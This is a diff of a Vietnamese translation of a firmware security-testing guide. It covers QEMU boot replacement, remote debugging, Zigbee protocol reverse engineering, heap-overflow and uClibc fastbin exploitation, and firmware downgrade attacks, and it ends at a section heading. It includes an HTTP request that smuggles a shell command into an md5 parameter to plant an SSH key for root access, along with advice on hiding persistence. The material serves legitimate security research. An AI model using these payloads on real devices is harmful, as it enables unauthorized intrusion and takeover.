-Khi nhà phân tích kiểm soát kernel QEMU, initramfs và các đĩa ảo, có thể khởi động root đã chỉnh sửa bằng cách thay PID 1 xác minh của nhà cung cấp bằng một init nhỏ được liên kết tĩnh. Đây là **thay thế chuỗi khởi động trong phòng lab**, không phải phá vỡ dm-verity, chữ ký RSA, Secure Boot hay khóa được TPM niêm phong.<sup>[[11]](#references)</sup>
+Khi nhà phân tích kiểm soát kernel QEMU, initramfs và các đĩa ảo, có thể khởi động root đã sửa đổi bằng cách thay PID 1 xác minh của nhà cung cấp bằng một init nhỏ được liên kết tĩnh. Đây là một **thay thế chuỗi khởi động trong phòng thí nghiệm**, không phải phá vỡ dm-verity, chữ ký RSA, Secure Boot hay khóa được niêm phong bằng TPM.<sup>[[11]](#references)</sup>
 
-Init thay thế nên mô phỏng các phần vận hành của quy trình khởi động ban đầu: mount `devtmpfs`, gọi `setsid()`, kết nối `/dev/console` với các file descriptor 0–2, mount `/proc` và `/sys`, chờ thiết bị block được cung cấp, mount root đã chỉnh sửa ở chế độ chỉ đọc, tháo các pseudo-filesystem của root cũ, chuyển mount mới lên `/`, gọi `chroot` và `execve()` `/sbin/init` nguyên bản của firmware. Tháo `/dev`, `/proc` và `/sys` **trước** `MS_MOVE` giúp tránh vô tình tháo các điểm mount thuộc root mới.<sup>[[11]](#references)</sup>
+Init thay thế nên mô phỏng các bước vận hành của quy trình khởi động ban đầu: gắn `devtmpfs`, gọi `setsid()`, kết nối `/dev/console` với các bộ mô tả tệp 0–2, gắn `/proc` và `/sys`, chờ thiết bị khối được cung cấp, gắn root đã chỉnh sửa ở chế độ chỉ đọc, tháo các hệ thống tệp giả của root cũ, chuyển điểm gắn mới sang `/`, gọi `chroot` và `execve()` để chạy `/sbin/init` nguyên bản của firmware. Tháo `/dev`, `/proc` và `/sys` **trước** `MS_MOVE` để tránh vô tình tháo các điểm gắn thuộc root mới.<sup>[[11]](#references)</sup>
 
-Giữ trạng thái thiết bị có thể thay đổi tách biệt khỏi root bất biến đã chỉnh sửa. Một overlay qcow2 có thể giữ nguyên trạng thái LVM của đĩa gốc, trong khi một đĩa virtio chỉ đọc thứ hai cung cấp SquashFS đã chỉnh sửa:<sup>[[11]](#references)</sup>
+Giữ trạng thái thiết bị có thể thay đổi tách biệt với root bất biến đã chỉnh sửa. Một lớp phủ qcow2 có thể giữ nguyên trạng thái LVM của đĩa gốc, trong khi một đĩa virtio chỉ đọc thứ hai cung cấp SquashFS đã chỉnh sửa:<sup>[[11]](#references)</sup>
 
 ```bash
 qemu-img create -f qcow2 -F raw -b emmc.raw overlay.qcow2
@@ -476,9 +476,9 @@ qemu-system-x86_64 ... -kernel bzImage -initrd custom-initramfs.cpio.gz \
   -drive if=virtio,format=raw,readonly=on,file=rootfs-edited.squashfs
 ```
 
-#### Gỡ lỗi trạng thái image ngoại tuyến
+#### <span class="translation-source-anchor" id="offline-image-state-debugging"></span>Gỡ lỗi trạng thái ảnh ngoại tuyến
 
-Kiểm tra trạng thái lưu trữ bên ngoài guest khi quá trình khởi động chậm, các startup script phá hoại hoặc việc ghi log trên console không đáng tin cậy khiến khó xác định lỗi. Không bao giờ gắn một overlay mà VM đang chạy sử dụng; hiển thị nó bằng `qemu-nbd`, giới hạn việc dò tìm LVM vào phân vùng NBD dự kiến và vô hiệu hóa volume group trước khi ngắt kết nối.<sup>[[11]](#references)</sup>
+Kiểm tra trạng thái lưu trữ bên ngoài máy khách khi quá trình khởi động chậm, tập lệnh khởi động có tính phá hủy hoặc ghi nhật ký console không đáng tin cậy khiến khó xác định lỗi. Không bao giờ gắn một lớp phủ mà máy ảo đang chạy sử dụng; cung cấp nó bằng `qemu-nbd`, giới hạn việc phát hiện LVM trong phân vùng NBD dự kiến và vô hiệu hóa nhóm ổ đĩa trước khi ngắt kết nối.<sup>[[11]](#references)</sup>
 
 ```bash
 sudo modprobe nbd max_part=16
@@ -489,17 +489,17 @@ sudo vgchange -an VG_NAME
 sudo qemu-nbd --disconnect /dev/nbd0
 ```
 
-Để cô lập lỗi có thể lặp lại, hãy ghi các tệp đánh dấu có dấu thời gian vào một volume có thể ghi ổn định và xác minh chúng khi offline; `/dev/kmsg`, FIFO và các console tạm thời có thể gây kết quả âm tính giả do giới hạn tốc độ hoặc tiến trình kết thúc sớm. Ngoài ra, hãy so sánh chính xác các giao diện giữa các lớp trước khi thay đổi mã không liên quan: `uname -r` so với `/lib/modules/`, các tính năng ext4 trên đĩa so với cấu hình kernel, và thế hệ Mesa `libGL` so với ABI của trình điều khiển DRI và tên trình điều khiển suy ra từ PCI. Một thành phần có thể tồn tại, thậm chí `dlopen()` thành công, nhưng vẫn không sử dụng được vì thành phần tiêu thụ nó yêu cầu ABI khác.<sup>[[11]](#references)</sup>
+Để cô lập lỗi có thể lặp lại, hãy ghi các tệp đánh dấu có dấu thời gian vào một ổ đĩa ghi được ổn định rồi xác minh chúng khi ngoại tuyến; `/dev/kmsg`, FIFO và console tạm thời có thể cho kết quả âm tính giả do giới hạn tốc độ hoặc tiến trình kết thúc sớm. Ngoài ra, hãy so sánh chính xác các giao diện giữa những lớp trước khi thay đổi mã không liên quan: `uname -r` với `/lib/modules/`, các tính năng ext4 trên đĩa với cấu hình kernel, và thế hệ `libGL` của Mesa với ABI trình điều khiển DRI cùng tên trình điều khiển suy ra từ PCI. Một thành phần có thể tồn tại, thậm chí `dlopen()` thành công, nhưng vẫn không sử dụng được vì thành phần tiêu thụ nó yêu cầu ABI khác.<sup>[[11]](#references)</sup>
 
-## Phân tích động trong thực tế
+## <span class="translation-source-anchor" id="dynamic-analysis-in-practice"></span>Phân tích động trong thực tế
 
-Ở giai đoạn này, môi trường thiết bị thực hoặc giả lập được dùng để phân tích. Việc duy trì quyền truy cập shell vào hệ điều hành và hệ thống tệp là rất quan trọng. Mô phỏng có thể không bắt chước chính xác các tương tác phần cứng, khiến đôi lúc cần khởi động lại trình giả lập. Quá trình phân tích nên xem xét lại hệ thống tệp, khai thác các trang web và dịch vụ mạng bị lộ, cũng như tìm hiểu các lỗ hổng bootloader. Kiểm tra tính toàn vẹn firmware rất quan trọng để xác định các lỗ hổng backdoor tiềm ẩn.
+Ở giai đoạn này, môi trường thiết bị thật hoặc mô phỏng được dùng để phân tích. Điều thiết yếu là duy trì quyền truy cập shell vào hệ điều hành và hệ thống tệp. Mô phỏng có thể không tái hiện chính xác các tương tác với phần cứng, do đó đôi khi cần khởi động lại quá trình mô phỏng. Phân tích nên kiểm tra lại hệ thống tệp, khai thác các trang web và dịch vụ mạng đang lộ ra, đồng thời khảo sát các lỗ hổng của bộ nạp khởi động. Các bài kiểm tra tính toàn vẹn của firmware rất quan trọng để xác định những lỗ hổng cửa hậu tiềm ẩn.
 
-## Kỹ thuật phân tích runtime
+## <span class="translation-source-anchor" id="runtime-analysis-techniques"></span>Kỹ thuật phân tích lúc chạy
 
-Phân tích runtime bao gồm tương tác với một tiến trình hoặc binary trong môi trường vận hành của nó, sử dụng các công cụ như gdb-multiarch, Frida và Ghidra để đặt breakpoint và xác định lỗ hổng thông qua fuzzing cùng các kỹ thuật khác.
+Phân tích lúc chạy bao gồm tương tác với một tiến trình hoặc tệp nhị phân trong môi trường hoạt động của nó, sử dụng các công cụ như gdb-multiarch, Frida và Ghidra để đặt điểm dừng và xác định lỗ hổng thông qua fuzzing cùng các kỹ thuật khác.
 
-Với các mục tiêu nhúng không có debugger đầy đủ, **hãy sao chép một `gdbserver` được liên kết tĩnh** vào thiết bị rồi kết nối từ xa:<sup>[[6]](#references)</sup>
+Với các mục tiêu nhúng không có trình gỡ lỗi đầy đủ, **hãy sao chép `gdbserver` được liên kết tĩnh** vào thiết bị rồi kết nối từ xa:<sup>[[6]](#references)</sup>
 
 ```bash
 # On device
@@ -512,101 +512,101 @@ gdb-multiarch /path/to/targetd
 target remote <device-ip>:1234
 ```
 
-### Ánh xạ thông điệp Zigbee / radio-co-processor
+### <span class="translation-source-anchor" id="zigbee--radio-co-processor-message-mapping"></span>Ánh xạ thông điệp Zigbee / bộ đồng xử lý vô tuyến
 
-Trên các hub IoT, stack RF thường được chia giữa **radio MCU** và một tiến trình userland Linux. Một quy trình hữu ích là ánh xạ đường đi:<sup>[[8]](#references)</sup>
+Trên các hub IoT, ngăn xếp RF thường được chia giữa một **MCU vô tuyến** và một tiến trình userland Linux. Một quy trình hữu ích là ánh xạ đường đi:<sup>[[8]](#references)</sup>
 
-1. **RF frame** truyền qua không trung
-2. **Parser phía controller** trên radio MCU
-3. **Giao thức văn bản hoặc TLV qua serial/UART** được chuyển tiếp đến Linux (ví dụ `/dev/tty*`)
-4. **Application dispatcher** trong daemon chính
-5. **Protocol-specific handler / state machine**
+1. **Khung RF** truyền qua không trung
+2. **Bộ phân tích cú pháp phía bộ điều khiển** trên MCU vô tuyến
+3. **Văn bản nối tiếp/UART hoặc giao thức TLV** được chuyển tiếp đến Linux (ví dụ `/dev/tty*`)
+4. **Bộ điều phối ứng dụng** trong daemon chính
+5. **Bộ xử lý / máy trạng thái dành riêng cho giao thức**
 
-Kiến trúc này tạo ra hai mục tiêu reverse engineering thay vì một. Nếu controller chuyển đổi RF frame nhị phân thành giao thức dạng văn bản như `Group,Command,arg1,arg2,...`, hãy xác định:
+Kiến trúc này tạo ra hai mục tiêu dịch ngược thay vì một. Nếu bộ điều khiển chuyển đổi các khung vô tuyến nhị phân thành một giao thức dạng văn bản như `Group,Command,arg1,arg2,...`, hãy khôi phục:
 
-- Các **message group** và bảng dispatch
-- Những thông điệp nào có thể đến từ **network** so với từ chính controller
-- Các trường phân biệt chính xác dành riêng cho nhà sản xuất (ví dụ Zigbee `manufacturer_code` và `cluster_command` tùy chỉnh)
-- Những handler chỉ có thể truy cập trong các giai đoạn **commissioning**, discovery hoặc tải firmware/model
+- Các **nhóm thông điệp** và bảng điều phối
+- Những thông điệp nào có thể đến từ **mạng** thay vì chính bộ điều khiển
+- Các **trường phân biệt chính xác dành riêng cho nhà sản xuất** (ví dụ `manufacturer_code` của Zigbee và `cluster_command` tùy chỉnh)
+- Những bộ xử lý nào chỉ có thể được truy cập trong các giai đoạn **ghép nối vào mạng**, khám phá hoặc tải xuống firmware/mô hình
 
-Riêng với Zigbee, hãy ghi lại lưu lượng pairing và kiểm tra xem mục tiêu có còn sử dụng **Link Key** mặc định `ZigBeeAlliance09` hay không. Nếu có, việc sniff lưu lượng commissioning có thể làm lộ **Network Key**. Install code của Zigbee 3.0 giúp giảm nguy cơ này, vì vậy hãy ghi nhận thiết bị được kiểm thử có thực sự bắt buộc sử dụng chúng hay không.
+Riêng với Zigbee, hãy thu thập lưu lượng ghép nối và kiểm tra xem thiết bị mục tiêu có còn dựa vào **Khóa liên kết** mặc định `ZigBeeAlliance09` hay không. Nếu có, việc nghe lén lưu lượng ghép nối có thể làm lộ **Khóa mạng**. Mã cài đặt Zigbee 3.0 giúp giảm nguy cơ này, vì vậy hãy ghi nhận liệu thiết bị được kiểm thử có thực sự bắt buộc sử dụng chúng hay không.
 
-### Handler giao thức riêng của nhà sản xuất và khả năng truy cập bị giới hạn bởi FSM
+### <span class="translation-source-anchor" id="manufacturer-specific-protocol-handlers-and-fsm-gated-reachability"></span>Bộ xử lý giao thức dành riêng cho nhà sản xuất và khả năng truy cập bị giới hạn bởi FSM
 
-Các lệnh Zigbee/ZCL riêng của nhà sản xuất thường là mục tiêu tốt hơn các cluster tiêu chuẩn vì chúng đi vào **mã phân tích cú pháp tùy chỉnh** và **FSM** nội bộ với các bước kiểm tra chưa được kiểm chứng kỹ lưỡng bằng tiêu chuẩn.<sup>[[8]](#references)</sup>
+Các lệnh Zigbee/ZCL dành riêng cho nhà cung cấp thường là mục tiêu tốt hơn các cụm lệnh tiêu chuẩn, vì chúng đi vào **mã phân tích cú pháp tùy chỉnh** và các **FSM** nội bộ có quy trình xác thực ít được thử nghiệm thực tế hơn.<sup>[[8]](#references)</sup>
 
 Quy trình thực tế:
 
-- Reverse command dispatcher cho đến khi tìm thấy **handler chỉ dành cho nhà sản xuất**.
-- Khôi phục các bảng **FSM state**, **event**, **check**, **action** và **next-state**.
-- Xác định các **transitional state** tự động chuyển tiếp, cũng như các nhánh retry/error mà cuối cùng sẽ reset hoặc giải phóng state do attacker kiểm soát.
-- Xác nhận những trao đổi giao thức hợp lệ nào cần thiết để đưa daemon vào state dễ bị tấn công, thay vì cho rằng handler có lỗi luôn có thể truy cập.
+- Dịch ngược bộ điều phối lệnh cho đến khi tìm thấy **bộ xử lý chỉ dành cho nhà cung cấp**.
+- Khôi phục các bảng **trạng thái FSM**, **sự kiện**, **điều kiện kiểm tra**, **hành động** và **trạng thái kế tiếp** .
+- Xác định **các trạng thái chuyển tiếp** tự động tiến tới trạng thái kế tiếp, cùng các nhánh thử lại/lỗi cuối cùng sẽ đặt lại hoặc giải phóng trạng thái do kẻ tấn công kiểm soát.
+- Xác nhận những trao đổi giao thức hợp lệ nào cần thiết để đưa daemon vào trạng thái dễ bị tấn công, thay vì cho rằng trình xử lý có lỗi luôn có thể được gọi.
 
-Với các giao thức nhạy cảm về thời gian, phát lại packet từ framework Python có thể quá chậm. Cách đáng tin cậy hơn là mô phỏng thiết bị hợp lệ trên phần cứng thật (ví dụ **nRF52840**) bằng stack cấp nhà sản xuất, để có thể đưa ra đúng **endpoint**, **attribute** và thời điểm commissioning.
+Với các giao thức nhạy cảm về thời gian, phát lại gói tin bằng một framework Python có thể quá chậm. Cách đáng tin cậy hơn là mô phỏng thiết bị hợp lệ trên phần cứng thực (ví dụ: **nRF52840**) bằng ngăn xếp cấp nhà cung cấp để có thể hiển thị đúng **điểm cuối**, **thuộc tính** và thời điểm ghép nối.
 
-### Lớp lỗi trong quá trình tải phân mảnh ở daemon nhúng
+### <span class="translation-source-anchor" id="fragmented-download-bug-class-in-embedded-daemons"></span>Lớp lỗi tải xuống phân mảnh trong daemon nhúng
 
-Một lớp lỗi firmware thường gặp xuất hiện trong quá trình tải xuống **blob/model/configuration phân mảnh**:<sup>[[8]](#references)</sup>
+Một lớp lỗi firmware thường gặp xuất hiện trong **quá trình tải xuống blob/mô hình/cấu hình phân mảnh**:<sup>[[8]](#references)</sup>
 
-1. **Fragment đầu tiên** (`offset == 0`) lưu `ctx->total_size` và cấp phát `malloc(total_size)`.
-2. Các fragment sau chỉ xác thực những trường **cục bộ theo packet** do attacker kiểm soát, chẳng hạn `packet_total_size >= offset + chunk_len`.
-3. Lệnh copy sử dụng `memcpy(&ctx->buffer[offset], chunk, chunk_len)` mà không kiểm tra kích thước so với **kích thước đã cấp phát ban đầu**.
+1. **Mảnh đầu tiên** (`offset == 0`) lưu `ctx->total_size` và cấp phát `malloc(total_size)`.
+2. Các mảnh tiếp theo chỉ xác thực các trường **cục bộ theo gói tin** do kẻ tấn công kiểm soát, chẳng hạn như `packet_total_size >= offset + chunk_len`.
+3. Thao tác sao chép sử dụng `memcpy(&ctx->buffer[offset], chunk, chunk_len)` mà không kiểm tra giới hạn với **kích thước được cấp phát ban đầu**.
 
-Điều này cho phép attacker gửi:
+Điều này cho phép kẻ tấn công gửi:
 
-- Fragment đầu tiên hợp lệ với tổng kích thước khai báo **nhỏ**, buộc cấp phát heap nhỏ.
-- Fragment sau có **offset như dự kiến** nhưng `chunk_len` lớn hơn.
-- Kích thước cục bộ theo packet giả mạo, thỏa mãn các bước kiểm tra mới nhưng vẫn làm tràn buffer đã cấp phát ban đầu.
+- Một mảnh đầu tiên hợp lệ có tổng kích thước khai báo **nhỏ** để buộc cấp phát một vùng heap nhỏ.
+- Một mảnh tiếp theo có **độ lệch dự kiến** nhưng `chunk_len` lớn hơn.
+- Một kích thước giả mạo cục bộ theo gói tin, thỏa mãn các kiểm tra mới nhưng vẫn gây tràn bộ đệm đã cấp phát ban đầu.
 
-Khi đường dẫn dễ bị tấn công nằm sau logic commissioning, quá trình khai thác phải bao gồm đủ **mô phỏng thiết bị** để đưa mục tiêu vào state tải model hoặc blob dự kiến trước khi gửi các fragment sai định dạng.
+Khi đường thực thi dễ bị tấn công nằm sau logic ghép nối, khai thác lỗ hổng phải bao gồm đủ **mô phỏng thiết bị** để đưa mục tiêu vào trạng thái tải xuống mô hình hoặc blob dự kiến trước khi gửi các mảnh sai định dạng.
 
-### Kích hoạt `free()` thông qua giao thức
+### <span class="translation-source-anchor" id="protocol-driven-free-triggers"></span>Kích hoạt `free()` thông qua giao thức
 
-Trong daemon nhúng, cách dễ nhất để kích hoạt khai thác heap metadata thường không phải là “chờ cleanup” mà là **buộc cơ chế xử lý lỗi của chính giao thức hoạt động**:<sup>[[8]](#references)</sup>
+Trong các daemon nhúng, cách dễ nhất để kích hoạt khai thác siêu dữ liệu heap thường không phải là “chờ dọn dẹp”, mà là **buộc cơ chế xử lý lỗi của chính giao thức hoạt động**:<sup>[[8]](#references)</sup>
 
-- Gửi các fragment tiếp theo sai định dạng để đưa FSM vào state **retry** hoặc **error**.
-- Vượt ngưỡng retry để daemon **reset context** và giải phóng buffer đã bị làm hỏng.
-- Dùng lệnh `free()` có thể dự đoán này để kích hoạt các primitive phía allocator trước khi tiến trình crash vì những nguyên nhân không liên quan.
+- Gửi các mảnh tiếp theo sai định dạng để đẩy FSM vào trạng thái **thử lại** hoặc **lỗi** .
+- Vượt ngưỡng thử lại để daemon **đặt lại ngữ cảnh** và giải phóng bộ đệm đã bị làm hỏng.
+- Dùng thao tác `free()` có thể dự đoán này để kích hoạt các thủ thuật ở phía bộ cấp phát trước khi tiến trình gặp sự cố vì những nguyên nhân không liên quan.
 
-Điều này đặc biệt hữu ích khi tấn công các allocator kiểu **musl/uClibc/dlmalloc** trong Linux nhúng, nơi việc làm hỏng chunk metadata có thể biến logic unlink/unbin thành primitive ghi. Một mẫu ổn định là làm hỏng **size field** để chuyển hướng quá trình duyệt allocator đến các **fake chunk được bố trí bên trong buffer bị tràn**, thay vì lập tức ghi đè các bin pointer thật khiến tiến trình crash.
+Cách này đặc biệt hữu ích khi nhắm vào các bộ cấp phát kiểu **musl/uClibc/dlmalloc** trên Linux nhúng, nơi việc làm hỏng siêu dữ liệu chunk có thể biến logic unlink/unbin thành một thủ thuật ghi. Một mẫu ổn định là làm hỏng **trường kích thước** để chuyển hướng quá trình duyệt của bộ cấp phát đến **các chunk giả được bố trí bên trong bộ đệm bị tràn**, thay vì lập tức ghi đè các con trỏ bin thực và làm tiến trình gặp sự cố.
 
-## Khai thác nhị phân và Proof-of-Concept
+## <span class="translation-source-anchor" id="binary-exploitation-and-proof-of-concept"></span>Khai thác nhị phân và bằng chứng khái niệm
 
-Phát triển PoC cho các lỗ hổng đã xác định đòi hỏi hiểu sâu kiến trúc mục tiêu và lập trình bằng các ngôn ngữ cấp thấp. Các cơ chế bảo vệ runtime nhị phân hiếm gặp trong hệ thống nhúng, nhưng khi có, có thể cần đến các kỹ thuật như Return Oriented Programming (ROP).
+Phát triển PoC cho các lỗ hổng đã xác định đòi hỏi hiểu biết sâu về kiến trúc mục tiêu và khả năng lập trình bằng các ngôn ngữ cấp thấp. Các cơ chế bảo vệ thời gian chạy nhị phân hiếm gặp trong hệ thống nhúng, nhưng khi có, có thể cần đến những kỹ thuật như Lập trình hướng trả về (ROP).
 
-### Ghi chú khai thác uClibc fastbin (Linux nhúng)
+### <span class="translation-source-anchor" id="uclibc-fastbin-exploitation-notes-embedded-linux"></span>Ghi chú khai thác fastbin của uClibc (Linux nhúng)
 
-- **Fastbin + consolidation:** uClibc sử dụng fastbin tương tự glibc. Một lần cấp phát lớn sau đó có thể kích hoạt `__malloc_consolidate()`, vì vậy mọi fake chunk đều phải vượt qua các bước kiểm tra (kích thước hợp lý, `fd = 0` và các chunk xung quanh được xem là "đang được sử dụng").<sup>[[6]](#references)</sup>
-- **Binary non-PIE khi bật ASLR:** nếu ASLR được bật nhưng binary chính là **non-PIE**, các địa chỉ `.data/.bss` bên trong binary sẽ ổn định. Có thể nhắm đến một vùng vốn đã giống header của heap chunk hợp lệ để đưa một lần cấp phát fastbin vào **bảng function pointer**.
-- **NUL dừng parser:** khi JSON được phân tích cú pháp, `\x00` trong payload có thể dừng quá trình phân tích nhưng vẫn giữ lại các byte phía sau do attacker kiểm soát để dùng cho stack pivot/ROP chain.
-- **Shellcode qua `/proc/self/mem`:** ROP chain gọi `open("/proc/self/mem")`, `lseek()` và `write()` có thể đặt shellcode thực thi được vào một mapping đã biết rồi nhảy đến đó.
+- **Fastbin + hợp nhất:** uClibc sử dụng fastbin tương tự glibc. Một lần cấp phát lớn về sau có thể kích hoạt `__malloc_consolidate()`, vì vậy mọi chunk giả phải vượt qua các bước kiểm tra (kích thước hợp lệ, `fd = 0` và các chunk xung quanh được xem là “đang sử dụng”).<sup>[[6]](#references)</sup>
+- **Nhị phân không phải PIE dưới ASLR:** nếu ASLR được bật nhưng tệp nhị phân chính là **không phải PIE**, các địa chỉ `.data/.bss` bên trong nhị phân sẽ ổn định. Bạn có thể nhắm đến một vùng vốn đã giống tiêu đề chunk heap hợp lệ để đưa một lần cấp phát fastbin vào **bảng con trỏ hàm**.
+- **Ký tự NUL khiến trình phân tích cú pháp dừng:** khi phân tích JSON, một `\x00` trong payload có thể làm quá trình phân tích dừng lại, đồng thời giữ lại các byte phía sau do kẻ tấn công kiểm soát để dùng cho stack pivot/chuỗi ROP.
+- **Shellcode qua `/proc/self/mem`:** một chuỗi ROP gọi `open("/proc/self/mem")`, `lseek()` và `write()` có thể ghi shellcode có thể thực thi vào một vùng ánh xạ đã biết rồi nhảy đến đó.
 
-## Hệ điều hành được chuẩn bị sẵn để phân tích firmware
+## <span class="translation-source-anchor" id="prepared-operating-systems-for-firmware-analysis"></span>Các hệ điều hành được chuẩn bị sẵn để phân tích firmware
 
-Các hệ điều hành như [AttifyOS](https://github.com/adi0x90/attifyos) và [EmbedOS](https://github.com/scriptingxss/EmbedOS) cung cấp các môi trường được cấu hình sẵn để kiểm thử bảo mật firmware, với các công cụ cần thiết.
+Các hệ điều hành như [AttifyOS](https://github.com/adi0x90/attifyos) và [EmbedOS](https://github.com/scriptingxss/EmbedOS) cung cấp môi trường được cấu hình sẵn để kiểm thử bảo mật firmware, với các công cụ cần thiết.
 
-## OS được chuẩn bị sẵn để phân tích Firmware
+## <span class="translation-source-anchor" id="prepared-oss-to-analyze-firmware"></span>Các hệ điều hành được chuẩn bị sẵn để phân tích firmware
 
-- [**AttifyOS**](https://github.com/adi0x90/attifyos): AttifyOS là một distro được thiết kế để hỗ trợ đánh giá bảo mật và pentesting thiết bị Internet of Things (IoT). Hệ điều hành này giúp tiết kiệm nhiều thời gian bằng cách cung cấp môi trường được cấu hình sẵn, tích hợp đầy đủ các công cụ cần thiết.
-- [**EmbedOS**](https://github.com/scriptingxss/EmbedOS): Hệ điều hành kiểm thử bảo mật nhúng dựa trên Ubuntu 18.04, được cài sẵn các công cụ kiểm thử bảo mật firmware.
+- [**AttifyOS**](https://github.com/adi0x90/attifyos): AttifyOS là một bản phân phối nhằm hỗ trợ bạn đánh giá bảo mật và kiểm thử xâm nhập các thiết bị Internet vạn vật (IoT). Hệ điều hành này giúp bạn tiết kiệm nhiều thời gian nhờ cung cấp môi trường được cấu hình sẵn, tích hợp mọi công cụ cần thiết.
+- [**EmbedOS**](https://github.com/scriptingxss/EmbedOS): Hệ điều hành kiểm thử bảo mật hệ thống nhúng dựa trên Ubuntu 18.04, được cài sẵn các công cụ kiểm thử bảo mật firmware.
 
-## Tấn công hạ cấp firmware và cơ chế cập nhật không an toàn
+## <span class="translation-source-anchor" id="firmware-downgrade-attacks--insecure-update-mechanisms"></span>Tấn công hạ cấp firmware và cơ chế cập nhật không an toàn
 
-Ngay cả khi nhà sản xuất triển khai kiểm tra chữ ký mật mã cho image firmware, **cơ chế bảo vệ rollback phiên bản (downgrade) thường bị bỏ qua**. Khi bootloader hoặc recovery loader chỉ xác minh chữ ký bằng public key nhúng sẵn nhưng không so sánh *phiên bản* (hoặc bộ đếm đơn điệu) của image đang được flash, attacker có thể cài đặt hợp lệ một **firmware cũ hơn, dễ bị tấn công nhưng vẫn mang chữ ký hợp lệ**, qua đó khôi phục các lỗ hổng đã được vá.<sup>[[4]](#references)</sup>
+Ngay cả khi nhà cung cấp triển khai kiểm tra chữ ký mật mã cho các ảnh firmware, **biện pháp bảo vệ chống quay lui phiên bản (hạ cấp) thường bị bỏ qua**. Khi bộ nạp khởi động hoặc bộ nạp khôi phục chỉ xác minh chữ ký bằng khóa công khai được nhúng nhưng không đối chiếu *phiên bản* (hoặc bộ đếm đơn điệu) của ảnh đang được nạp, kẻ tấn công có thể cài đặt hợp lệ một **firmware cũ hơn, có lỗ hổng nhưng vẫn mang chữ ký hợp lệ** , qua đó đưa trở lại các lỗ hổng đã được vá.<sup>[[4]](#references)</sup>
 
 Quy trình tấn công thường gặp:
 
-1. **Lấy một image cũ có chữ ký**
-   * Tải image từ cổng tải xuống công khai, CDN hoặc trang hỗ trợ của nhà sản xuất.
-   * Trích xuất image từ ứng dụng di động/desktop đi kèm (ví dụ bên trong Android APK tại `assets/firmware/`).
-   * Lấy image từ các kho lưu trữ bên thứ ba như VirusTotal, Internet Archive, diễn đàn, v.v.
-2. **Tải image lên hoặc cung cấp image cho thiết bị** qua bất kỳ kênh cập nhật nào có thể truy cập:
-   * Web UI, API của ứng dụng di động, USB, TFTP, MQTT, v.v.
-   * Nhiều thiết bị IoT tiêu dùng cung cấp endpoint HTTP(S) *không cần xác thực*, chấp nhận blob firmware mã hóa Base64, giải mã ở phía server rồi kích hoạt recovery/upgrade.
-3. Sau khi downgrade, khai thác lỗ hổng đã được vá trong bản phát hành mới hơn (ví dụ bộ lọc command injection được bổ sung sau đó).
-4. Nếu muốn, flash lại image mới nhất hoặc tắt cập nhật để tránh bị phát hiện sau khi đã có persistence.
+1. **Lấy một ảnh đã ký phiên bản cũ**
+   * Tải ảnh từ cổng tải xuống công khai, CDN hoặc trang hỗ trợ của nhà cung cấp.
+   * Trích xuất ảnh từ các ứng dụng di động/máy tính đi kèm (ví dụ: trong APK Android, tại `assets/firmware/`).
+   * Lấy ảnh từ các kho lưu trữ của bên thứ ba như VirusTotal, kho lưu trữ Internet, diễn đàn, v.v.
+2. **Tải lên hoặc cung cấp ảnh cho thiết bị** qua bất kỳ kênh cập nhật nào đang được mở:
+   * Giao diện web, API của ứng dụng di động, USB, TFTP, MQTT, v.v.
+   * Nhiều thiết bị IoT tiêu dùng cung cấp các điểm cuối HTTP(S) *không yêu cầu xác thực* , chấp nhận blob firmware được mã hóa Base64, giải mã ở phía máy chủ rồi kích hoạt quá trình khôi phục/nâng cấp.
+3. Sau khi hạ cấp, hãy khai thác một lỗ hổng đã được vá trong bản phát hành mới hơn (ví dụ: bộ lọc chèn lệnh được bổ sung sau này).
+4. Nếu muốn, hãy nạp lại ảnh mới nhất hoặc tắt cập nhật để tránh bị phát hiện sau khi đã thiết lập được cơ chế duy trì quyền truy cập.
 
-### Ví dụ: Command Injection sau khi downgrade
+### <span class="translation-source-anchor" id="example-command-injection-after-downgrade"></span>Ví dụ: Chèn lệnh sau khi hạ cấp
 
 ```http
 POST /check_image_and_trigger_recovery?md5=1; echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC...' >> /root/.ssh/authorized_keys HTTP/1.1
@@ -615,11 +615,11 @@ Content-Type: application/octet-stream
 Content-Length: 0
 ```
 
-Trong firmware dễ bị khai thác (đã bị downgrade), tham số `md5` được nối trực tiếp vào lệnh shell mà không qua bước làm sạch, cho phép injection các lệnh tùy ý (ở đây là bật quyền truy cập root bằng SSH key). Các phiên bản firmware sau này đã thêm bộ lọc ký tự cơ bản, nhưng việc thiếu cơ chế chống downgrade khiến bản sửa này trở nên vô hiệu.<sup>[[4]](#references)</sup>
+Trong firmware dễ bị tấn công (đã hạ cấp), tham số `md5` được nối trực tiếp vào một lệnh shell mà không được làm sạch, cho phép chèn các lệnh tùy ý (ở đây là bật quyền truy cập root bằng SSH key). Các phiên bản firmware mới hơn đã bổ sung bộ lọc ký tự cơ bản, nhưng việc không có cơ chế bảo vệ chống hạ cấp khiến bản sửa lỗi trở nên vô nghĩa.<sup>[[4]](#references)</sup>
 
-### Trích xuất firmware từ ứng dụng di động
+### <span class="translation-source-anchor" id="extracting-firmware-from-mobile-apps"></span>Trích xuất firmware từ ứng dụng di động
 
-Nhiều nhà cung cấp đóng gói toàn bộ image firmware bên trong ứng dụng di động đi kèm để ứng dụng có thể cập nhật thiết bị qua Bluetooth/Wi-Fi. Các gói này thường được lưu trữ dưới dạng không mã hóa trong APK/APEX tại các đường dẫn như `assets/fw/` hoặc `res/raw/`. Các công cụ như `apktool`, `ghidra` hoặc thậm chí `unzip` thông thường cho phép bạn trích xuất các image đã ký mà không cần chạm vào phần cứng thực tế.<sup>[[4]](#references)</sup>
+Nhiều nhà cung cấp đóng gói toàn bộ ảnh firmware bên trong ứng dụng di động đi kèm để ứng dụng có thể cập nhật thiết bị qua Bluetooth/Wi-Fi. Các gói này thường được lưu trữ không mã hóa trong APK/APEX tại những đường dẫn như `assets/fw/` hoặc `res/raw/`. Các công cụ như `apktool`, `ghidra`, hoặc thậm chí `unzip` thông thường cho phép bạn trích xuất ảnh đã ký mà không cần chạm vào phần cứng thực tế.<sup>[[4]](#references)</sup>
 
 ```
 $ apktool d vendor-app.apk -o vendor-app
@@ -627,82 +627,82 @@ $ ls vendor-app/assets/firmware
 firmware_v1.3.11.490_signed.bin
 ```
 
-### Bypass anti-rollback chỉ ở updater trong thiết kế khe A/B
+### <span class="translation-source-anchor" id="updater-only-anti-rollback-bypass-in-ab-slot-designs"></span>Vượt qua cơ chế chống quay lui chỉ có trong trình cập nhật ở thiết kế khe A/B
 
